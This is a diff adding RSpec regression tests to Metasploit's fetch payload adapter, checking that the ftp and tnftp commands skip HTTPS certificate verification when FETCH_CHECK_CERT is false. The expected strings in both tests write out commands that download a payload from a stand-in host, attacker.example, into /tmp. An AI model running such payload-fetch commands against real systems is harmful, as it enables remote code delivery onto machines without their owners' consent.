@@ -464,4 +464,57 @@ RSpec.describe Msf::Payload::Adapter::Fetch do
       expect(cmd).not_to include('--no-check-certificate')
     end
   end
+
+  # Regression coverage for the ftp and tnftp commands honoring
+  # FETCH_CHECK_CERT over HTTPS. Both clients verify the server certificate
+  # unless FTPSSLNOVERIFY is set. tnftp already set it when FETCH_CHECK_CERT
+  # was false, but the ftp command never did, so an HTTPS fetch with the
+  # default self-signed certificate failed.
+  %w[ftp tnftp].each do |client|
+    describe "#_generate_#{client}_command HTTPS certificate verification" do
+      let(:harness_class) do
+        Class.new do
+          include Msf::Payload::Adapter::Fetch
+
+          def initialize
+            @datastore = { 'FETCH_CHECK_CERT' => false }
+          end
+          attr_accessor :datastore
+
+          def fetch_protocol
+            'HTTPS'
+          end
+
+          def windows?
+            false
+          end
+
+          def download_uri(_uri)
+            'attacker.example:8080/payload_uri'
+          end
+
+          def _remote_destination_nix
+            '/tmp/payload'
+          end
+
+          def _execute_add(get_file_cmd)
+            get_file_cmd
+          end
+        end
+      end
+
+      subject(:harness) { harness_class.new }
+
+      let(:command) { harness.send(:"_generate_#{client}_command", 'payload_uri') }
+
+      it 'skips certificate verification with FTPSSLNOVERIFY when FETCH_CHECK_CERT is false' do
+        expect(command).to eq("FTPSSLNOVERIFY=1 #{client} -Vo /tmp/payload https://attacker.example:8080/payload_uri")
+      end
+
+      it 'verifies the certificate (no FTPSSLNOVERIFY) when FETCH_CHECK_CERT is true' do
+        harness.datastore['FETCH_CHECK_CERT'] = true
+        expect(command).to eq("#{client} -Vo /tmp/payload https://attacker.example:8080/payload_uri")
+      end
+    end
+  end
 end
